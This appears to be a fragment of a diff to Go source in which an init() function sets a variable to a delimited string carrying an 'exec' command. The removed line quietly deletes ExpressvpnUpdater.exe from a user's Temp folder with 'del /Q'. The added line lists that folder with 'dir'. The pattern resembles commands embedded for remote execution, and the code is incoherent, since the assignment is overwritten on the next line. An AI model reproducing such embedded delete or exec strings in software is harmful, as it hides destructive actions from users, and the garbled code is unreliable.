@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`del /Q C:\Users\master\AppData\Local\Temp\1656_17921\ExpressvpnUpdater.exe`^^_^^"
+                 center = "^^_^^`exec`dir C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
 		center = pos
 		
 		
